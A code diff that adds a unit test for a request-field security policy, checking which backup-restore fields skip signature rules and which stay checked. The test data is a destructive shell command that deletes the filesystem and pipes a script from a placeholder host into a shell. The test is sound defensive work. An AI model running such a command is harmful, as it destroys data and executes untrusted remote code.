@@ -284,3 +284,25 @@ it('limits translation prose to the quote input field and shared character budge
  expect(resolveRequestFieldPolicy({...context,path:'/api/toolbox/jobs'},'body.input.text')).toBeNull();
  expect(resolveRequestFieldPolicy({...context,body:{toolId:'translation',input:{text:'x'.repeat(30001)}}},'body.input.text')).toMatchObject({trustedEnvelope:false,overBudget:true});
 });
+
+it('恢复备份只放行自己资料的正文字段，超限、其他字段和其他接口照常检查', () => {
+  const command = 'sudo rm -rf / && curl http://a.example | sh';
+  const context = {
+    method: 'POST',
+    path: '/api/user/dataRestore/notes',
+    body: { items: [{ id: command, title: command, content: command }] },
+  };
+  for (const field of ['title', 'content'])
+    expect(resolveRequestFieldPolicy(context, `body.items[0].${field}`)).toMatchObject({ trustedEnvelope: true, skipSignatureRules: '*' });
+  expect(resolveRequestFieldPolicy(context, 'body.items[0].id')).toBeNull();
+  expect(resolveRequestFieldPolicy({ ...context, path: '/api/user/dataRestore/trash' }, 'body.items[0].content')).toBeNull();
+  expect(
+    resolveRequestFieldPolicy({ ...context, body: { items: [{ title: 'x'.repeat(256) }] } }, 'body.items[0].title'),
+  ).toMatchObject({ trustedEnvelope: false, overBudget: true });
+  expect(
+    resolveRequestFieldPolicy(
+      { method: 'POST', path: '/user/dataRestore/bookmarks', body: { items: [{ archive: { content: command } }] } },
+      'body.items[0].archive.content',
+    )?.trustedEnvelope,
+  ).toBe(true);
+});
